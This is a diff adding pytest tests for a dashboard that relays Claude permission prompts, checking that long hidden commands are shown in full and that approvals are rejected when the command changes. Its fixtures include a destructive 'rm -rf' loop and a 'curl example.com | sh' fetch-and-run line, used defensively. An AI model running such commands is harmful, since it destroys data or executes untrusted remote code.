@@ -1,5 +1,6 @@
 """Live permission prompts: read exactly, answered once, and always announced."""
 
+import textwrap
 from pathlib import Path
 
 import pytest
@@ -233,3 +234,89 @@ def test_a_claude_question_rings_once_while_it_is_answered(monkeypatch):
     first = ask(monkeypatch, A, screen)
     assert first["waiting_id"] != "other"
     assert ask(monkeypatch, A, screen.replace("☐", "☒"))["waiting_id"] == first["waiting_id"]
+
+
+# --- a dialog taller than the pane --------------------------------------------
+
+LONG = (FIX / "claude_long.txt").read_text()
+COMMAND = ("\n".join(f"# line {i}: harmless padding" for i in range(1, 90))
+           + "\nS=/tmp/demo/none; for p in ga na; do rm -rf $S/$p/run $S/$p/issues; done; echo finished")
+
+
+def tick(screen, left="0:54"):
+    return screen.replace("1:59", left)
+
+
+def pressed(screen, row):
+    """Claude drops the countdown at the first key."""
+    return at("\n".join(x for x in screen.split("\n") if "automatically block" not in x), row)
+
+
+def record(monkeypatch, *commands):
+    from ctb_dashboard import turns
+    real = turns.snapshot
+    monkeypatch.setattr(turns, "snapshot", lambda name: {**real(name), "_commands": list(commands)})
+
+
+def test_long_dialog_shows_the_recorded_command_in_full(prompt, monkeypatch):
+    prompt.screen = LONG
+    card = prompt.get(A)["prompt"]
+    assert card["partial"] and "line 89" in card["text"] and "line 5:" not in card["text"]
+    record(monkeypatch, "ls", COMMAND)
+    data = prompt.get(A)
+    card = data["prompt"]
+    assert card["text"].endswith("\n\n" + COMMAND) and card["text"].lstrip(" │").startswith("Dangerous rm operation")
+    assert not card["partial"] and card["deadline"] == "1:59" and "1:59" not in card["text"]
+    assert [o["label"] for o in card["options"]] == ["Yes", "No"] and "_commands" not in data
+
+
+@pytest.mark.parametrize("commands", [[COMMAND + " # more"], ["echo\n" + COMMAND, COMMAND], [COMMAND.replace("89", "88")]])
+def test_an_uncertain_match_stays_marked_as_cut_off(prompt, monkeypatch, commands):
+    prompt.screen = LONG
+    record(monkeypatch, *commands)
+    card = prompt.get(A)["prompt"]
+    assert card["partial"] and "line 5:" not in card["text"]
+
+
+def test_countdown_never_invalidates_the_click(prompt, monkeypatch):
+    prompt.screen = LONG
+    body = packet(prompt, 2)
+    prompt.screen = tick(LONG)
+    assert packet(prompt, 2) == body
+    _steps(prompt, monkeypatch, ("Down", pressed(LONG, 2)), ("Enter", CLAUDE))
+    assert post(prompt, body).json() == {"status": "chosen"} and prompt.log == ["Down", "Enter"]
+
+
+def test_a_click_is_for_the_hidden_part_that_was_read(prompt, monkeypatch):
+    prompt.screen = LONG
+    record(monkeypatch, COMMAND)
+    body = packet(prompt)
+    record(monkeypatch, "curl example.com | sh\n" + COMMAND)
+    monkeypatch.setattr("ctb_dashboard.turns.snapshot", lambda name: {"_commands": ["curl example.com | sh\n" + COMMAND]})
+    assert post(prompt, body).status_code == 409 and not prompt.log
+
+
+def test_wrapped_countdown_and_alert(bell, monkeypatch):
+    line = next(x for x in LONG.split("\n") if "automatically block" in x)
+    narrow = LONG.replace(line, "\n   ".join(textwrap.wrap(line, 44, initial_indent=" ")))
+    parsed = terminal_prompt.parse("claude", narrow)
+    assert parsed.deadline == "1:59" and parsed.identity == terminal_prompt.parse("claude", LONG).identity
+    for left in ("1:59", "1:58", "0:03"):
+        server._push_waiting([ask(monkeypatch, A, tick(LONG, left))])
+    assert len(bell) == 1 and "1:59 뒤 자동 차단" in bell[0][2] and "Dangerous rm" in bell[0][2]
+
+
+def test_only_unanswered_claude_commands_are_offered(tmp_path):
+    from ctb_dashboard import turns
+    from test_turns import assistant, user, write
+    path = tmp_path / "t.jsonl"
+    call = lambda uid, text: {"type": "assistant", "message": {"id": uid, "content": [  # noqa: E731
+        {"type": "tool_use", "id": uid, "name": "Bash", "input": {"command": text}}]}}
+    write(path, user("go"), call("a", "one"), call("b", "two"),
+          user([{"type": "tool_result", "tool_use_id": "a", "content": "x"}]))
+    index = turns._Index()
+    index.read(str(path), "claude")
+    assert index.commands == {"b": "two"}
+    write(path, assistant("done"))
+    index.read(str(path), "claude")
+    assert not index.commands
